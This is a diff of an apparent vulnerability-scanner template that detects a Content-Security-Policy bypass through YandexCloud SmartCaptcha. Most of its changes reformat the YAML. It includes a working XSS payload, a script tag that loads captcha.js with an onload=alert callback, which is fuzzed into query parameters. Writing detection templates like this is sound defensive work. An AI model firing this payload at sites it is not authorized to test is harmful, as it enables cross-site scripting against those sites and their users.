@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,yandexcloud-smartcaptcha,vuln
 
+  description: A security control (Content Security Policy or CSP) on the website can be bypassed because of its integration with YandexCloud SmartCaptcha. This could allow attackers to inject malicious code, risking data theft or website compromise. The IT team should review and strengthen the CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "yandexcloud.net"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "yandexcloud.net"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: yandexcloud_smartcaptcha_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: yandexcloud_smartcaptcha_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://smartcaptcha.yandexcloud.net/captcha.js?render=onload&onload=alert"></script>'
+  payloads:
+    injection:
+    - '<script src="https://smartcaptcha.yandexcloud.net/captcha.js?render=onload&onload=alert"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "yandexcloud_smartcaptcha_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "yandexcloud_smartcaptcha_csp_xss == true"
 # digest: 4b0a00483046022100bef8c2218d5be5dd7bde364403dac6a249bc88655bf6fd1807b79b27f9e17788022100d5132299c9cf9eb3ab2188eeb67ec2bf21da6166deda304183c10bf5e24b0ce1:922c64590222798bb761d5b6d8e72950
